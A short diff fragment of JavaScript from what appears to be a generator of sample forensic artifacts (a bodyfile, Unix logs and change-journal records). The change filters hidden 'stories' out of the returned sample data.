+    if (nixLogs) return [{ file: new File([text()], name, { type: "text/plain" }), path: "bodyfile/bodyfile.txt" },
+      ...nixLogs.map(([path, content]) => ({ file: new File([content], path.slice(path.lastIndexOf("/") + 1)), path }))];
     const VOLUME = "\\VOLUME{01dc5f0a1b2c3d4e-6a7b8c9d}\\", ends = `2026-03-${two(Math.min(28, Number(chosen.days.match(/(\d+) Mar/g).pop().split(" ")[0]) + 1))} 23:59:59`;
 
     // The change journal: a record for each change to a name, oldest first. A change is written as it happens
@@ -1604,7 +1851,7 @@ window.JEB_SAMPLE = (() => {
     out.push(...records(kept));
     return out;
   }
-  return { cells: [...cells.values()], stories: STORIES.map(({ id, title, days, line, steps }) => ({ id, title, days, line, steps })), file, collection };
+  return { cells: [...cells.values()], stories: STORIES.filter((s) => !s.hidden).map(({ id, title, days, line, steps }) => ({ id, title, days, line, steps })), file, collection };
   // kit]
   // pii: return {
   // pii:   cells: [...cells.values()],
